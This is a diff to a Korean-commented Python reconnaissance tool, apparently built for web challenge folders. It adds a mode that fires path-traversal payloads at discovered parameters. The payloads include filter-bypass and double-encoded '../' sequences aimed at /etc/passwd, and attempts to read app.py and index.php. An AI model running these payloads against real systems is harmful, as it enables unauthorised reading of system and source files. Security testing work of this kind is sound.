@@ -4,6 +4,7 @@
 사용법 (저장소 루트에서, requests가 있는 파이썬으로):
   python3 tools/recon.py map      문제폴더   가입·로그인·탐색·접근 제어·파라미터까지 한 번에 → recon_map.md
   python3 tools/recon.py params   문제폴더 /경로 [--value 값]   한 경로의 숨은 파라미터만 다시 찾기
+  python3 tools/recon.py params   문제폴더 /경로 --paths     파일을 다루는 경로: 경로 조작값을 우회 방식별로 넣는다
   python3 tools/recon.py coverage 문제폴더   저장된 요청을 읽어 입력 × 시험 종류 중 안 해본 것을 출력 (요청 없음)
   python3 tools/recon.py hidden   문제폴더   찾은 경로에서 답이 없을 때만: 흔한 경로 이름 확인
 
@@ -58,6 +59,12 @@ callback cb goto dest host domain site feed proxy fetch load include inc lang lo
 level access token code hash sig secret auth session version v data json xml content text body value edit print raw
 export import status state flag all full detail details
 """.split()
+
+# 경로 조작 확인값. 필터를 만나는 방식별로 하나씩: 그대로, 한 번만 지우는 필터(겹쳐 쓰기, 끼워 넣기), 디코딩 한 번 더, 절대경로.
+# probe가 보낼 때 한 번 인코딩하므로 %2f는 서버에 %252f로 가서 두 번 디코딩하는 곳을 확인한다.
+PATHS = [p for f in ("etc/passwd",) for p in ("../" * 8 + f, "....//" * 8 + f, "..%2f" * 8 + f, "%2e%2e%2f" * 8 + f,
+                                              "..././" * 8 + f, "/" + f)]
+PATHS += ["../app.py", "....//app.py", "..%2fapp.py", "../index.php", "....//index.php", "..%2findex.php"]
 
 HIDDEN = """
 admin admin/login administrator manage manager management console dashboard staff internal private secret hidden
@@ -734,8 +741,9 @@ class Recon:
             h = len(ns) // 2
             go(ns[:h])
             go(ns[h:])
-        for i in range(0, len(names), GROUP):
-            go(names[i:i + GROUP])
+        size = max(5, min(GROUP, 3500 // (len(quote(value)) + 12)))  # 주소가 길어 서버가 거절하는 것을 막는다
+        for i in range(0, len(names), size):
+            go(names[i:i + size])
         return found, c.count - start, f"요청 상한 {MAX_PROBE}에 닿아 일부만 봄" if cut else ""
 
     def find_params(self, labels):
@@ -1040,6 +1048,7 @@ def main():
     ap.add_argument("folder", help="문제 폴더")
     ap.add_argument("path", nargs="?", help="params: 볼 경로 (예: /items/3)")
     ap.add_argument("--value", default="1", help="params: 넣을 값 (기본 1). 내 다른 데이터의 번호가 가장 좋다")
+    ap.add_argument("--paths", action="store_true", help="params: 값 대신 경로 조작 확인값(필터 우회, 이중 인코딩 포함)을 차례로 넣는다")
     ap.add_argument("--as", dest="who", default="A", help="params: 어느 세션으로 (A, B, 익명. 기본 A)")
     ap.add_argument("--delay", type=float, default=0.5, help="요청 간격 초 (기본 0.5)")
     ap.add_argument("--no-create", action="store_true", help="map: 내 데이터를 만들지 않는다")
@@ -1063,15 +1072,21 @@ def main():
     if d:
         rc.own_words = [x["name"] for f in d["forms"] for x in f["fields"]] + [
             w for k in d["gets"] for w in re.split(r"[^A-Za-z_]+", k) if len(w) > 1]
-    found, n, note = rc.probe(a.who, url, a.value)
-    if d:
-        d["params"].setdefault(ukey(url), {})[a.value] = {"found": {k: v[0] for k, v in found.items()}, "requests": n, "note": note}
-        rj.write_text(json.dumps(d, ensure_ascii=False, indent=1), encoding="utf-8")
-    print(f"요청 {n}회. {note}")
-    for k, (why, f, _) in found.items():
-        print(f"- {k}={a.value}: {why} ({f})")
-    if not found:
-        print("- 반응 없음")
+    total, any_hit = 0, False
+    for value in PATHS if a.paths else [a.value]:
+        found, n, note = rc.probe(a.who, url, value)
+        total += n
+        if d:
+            d["params"].setdefault(ukey(url), {})[value] = {"found": {k: v[0] for k, v in found.items()}, "requests": n, "note": note}
+            rj.write_text(json.dumps(d, ensure_ascii=False, indent=1), encoding="utf-8")
+        if note:
+            print(note)
+        for k, (why, f, _) in found.items():
+            any_hit = True
+            print(f"- {k}={value}: {why} ({f})", flush=True)
+        if found and a.paths:
+            break  # 통하는 방식을 찾았으면 나머지 우회는 시험하지 않는다
+    print(f"요청 {total}회" + ("" if any_hit else ". 반응 없음"))
 
 
 if __name__ == "__main__":
